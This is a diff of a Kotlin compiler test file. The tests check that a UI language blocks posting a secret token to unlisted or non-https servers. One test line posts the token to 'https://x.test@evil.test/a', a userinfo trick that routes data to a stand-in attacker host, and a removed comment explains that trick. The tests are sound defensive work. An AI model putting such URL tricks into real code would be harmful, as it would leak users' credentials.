@@ -522,7 +522,6 @@ class LangTest {
         compileError(w + " state u = \"https://x.test\"\n onTap: post(u, {t: token})\n Text { text: 1 } }").let { assertTrue(it, it.contains("server it goes to is written out")) }
         assertEquals(listOf("https://x.test:8443"), Compiler.compile(w + " onTap: post(\"https://X.test:8443\", {t: token})\n Text { text: 1 } }").secretHosts["token"])
         compileError(w + " onTap: post(\"http://x.test/a\", {t: token})\n Text { text: 1 } }").let { assertTrue(it, it.contains("only to an https:// server")) }
-        // A user name before the host would bind it to "x.test@evil.test", and send it to evil.test.
         compileError(w + " onTap: post(\"https://x.test@evil.test/a\", {t: token})\n Text { text: 1 } }").let { assertTrue(it, it.contains("server it goes to is written out")) }
         val many = "${'$'}{out == null ? \"a\" : \"b\"}".repeat(4)
         for (url in listOf("\"https://x.test/${'$'}{out}\"", "\"https://x.test/$many\"", "\"https://x.test?k=${'$'}{enc(token)}\"")) {
